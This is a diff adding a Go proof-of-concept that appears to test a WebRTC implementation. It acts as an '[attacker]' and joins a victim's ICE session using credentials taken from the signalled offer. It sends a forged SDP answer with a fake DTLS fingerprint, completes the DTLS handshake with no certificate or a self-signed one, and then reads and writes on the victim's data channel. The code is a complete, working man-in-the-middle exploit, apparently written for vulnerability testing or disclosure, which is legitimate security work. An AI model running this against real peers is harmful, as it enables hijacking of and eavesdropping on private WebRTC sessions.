@@ -1,0 +1,106 @@
+// Joins the ICE session with the signalled credentials, as the signalling server could, then
+// connects DTLS with no certificate, or with a wrong one when given any argument.
+package main
+
+import (
+	"context"
+	"crypto/tls"
+	"fmt"
+	"github.com/pion/datachannel"
+	"github.com/pion/dtls/v3"
+	"github.com/pion/dtls/v3/pkg/crypto/selfsign"
+	"github.com/pion/ice/v4"
+	"github.com/pion/logging"
+	"github.com/pion/sctp"
+	"net"
+	"os"
+	"regexp"
+	"strings"
+	"time"
+)
+
+func must(e error) {
+	if e != nil {
+		fmt.Println("[attacker]", e)
+		os.Exit(1)
+	}
+}
+func main() {
+	withCert := len(os.Args) > 1
+	var raw []byte
+	for {
+		b, e := os.ReadFile("offer.sdp")
+		if e == nil && strings.Contains(string(b), "a=ice-pwd") {
+			raw = b
+			break
+		}
+		time.Sleep(50 * time.Millisecond)
+	}
+	s := string(raw)
+	g := func(k string) string {
+		return strings.TrimSpace(regexp.MustCompile("a=" + k + ":(.*)").FindStringSubmatch(s)[1])
+	}
+	a, e := ice.NewAgentWithOptions(ice.WithNetworkTypes([]ice.NetworkType{ice.NetworkTypeUDP4}), ice.WithIncludeLoopback(), ice.WithInterfaceFilter(func(n string) bool { return n == "lo0" }), ice.WithMulticastDNSMode(ice.MulticastDNSModeDisabled))
+	must(e)
+	done := make(chan bool)
+	var cands []string
+	a.OnCandidate(func(c ice.Candidate) {
+		if c == nil {
+			close(done)
+			return
+		}
+		cands = append(cands, "a=candidate:"+c.Marshal())
+	})
+	must(a.GatherCandidates())
+	<-done
+	u, p, _ := a.GetLocalUserCredentials()
+	// fingerprint of the genuine peer, which the attacker does not possess
+	sdp := "v=0\r\no=- 1 1 IN IP4 127.0.0.1\r\ns=-\r\nt=0 0\r\na=group:BUNDLE 0\r\nm=application 9 UDP/DTLS/SCTP webrtc-datachannel\r\nc=IN IP4 0.0.0.0\r\na=mid:0\r\na=setup:active\r\na=ice-ufrag:" + u + "\r\na=ice-pwd:" + p + "\r\na=fingerprint:sha-256 " + strings.TrimSuffix(strings.Repeat("AB:", 32), ":") + "\r\na=sctp-port:5000\r\na=max-message-size:262144\r\n" + strings.Join(cands, "\r\n") + "\r\n"
+	os.WriteFile("answer.sdp", []byte(sdp), 0600)
+	os.WriteFile("answer.ok", nil, 0600)
+	for _, l := range strings.Split(s, "\r\n") {
+		if strings.HasPrefix(l, "a=candidate:") {
+			c, e := ice.UnmarshalCandidate(l[12:])
+			if e == nil {
+				a.AddRemoteCandidate(c)
+			}
+		}
+	}
+	ctx, cl := context.WithTimeout(context.Background(), 6*time.Second)
+	defer cl()
+	ic, e := a.Accept(ctx, g("ice-ufrag"), g("ice-pwd"))
+	must(e)
+	fmt.Println("[attacker] ICE up", withCert)
+	cfg := &dtls.Config{InsecureSkipVerify: true}
+	if withCert {
+		c, _ := selfsign.GenerateSelfSigned()
+		cfg.Certificates = []tls.Certificate{c}
+	}
+	d, e := dtls.Client(dtlsPC{ic}, ic.RemoteAddr(), cfg)
+	must(e)
+	e = d.HandshakeContext(ctx)
+	must(e)
+	fmt.Println("[attacker] DTLS handshake accepted, client certificate sent:", withCert)
+	as, e := sctp.Client(sctp.Config{NetConn: d, LoggerFactory: logging.NewDefaultLoggerFactory()})
+	must(e)
+	ch, e := datachannel.Accept(as, &datachannel.Config{LoggerFactory: logging.NewDefaultLoggerFactory()})
+	must(e)
+	b := make([]byte, 99)
+	n, e := ch.Read(b)
+	fmt.Printf("[attacker] read %q %v\n", b[:n], e)
+	ch.Write([]byte("hello-from-attacker"))
+	time.Sleep(time.Second)
+}
+
+type dtlsPC struct{ c net.Conn }
+
+func (p dtlsPC) ReadFrom(b []byte) (int, net.Addr, error) {
+	n, e := p.c.Read(b)
+	return n, p.c.RemoteAddr(), e
+}
+func (p dtlsPC) WriteTo(b []byte, _ net.Addr) (int, error) { return p.c.Write(b) }
+func (p dtlsPC) Close() error                              { return p.c.Close() }
+func (p dtlsPC) LocalAddr() net.Addr                       { return p.c.LocalAddr() }
+func (p dtlsPC) SetDeadline(t time.Time) error             { return p.c.SetDeadline(t) }
+func (p dtlsPC) SetReadDeadline(t time.Time) error         { return p.c.SetReadDeadline(t) }
+func (p dtlsPC) SetWriteDeadline(t time.Time) error        { return p.c.SetWriteDeadline(t) }
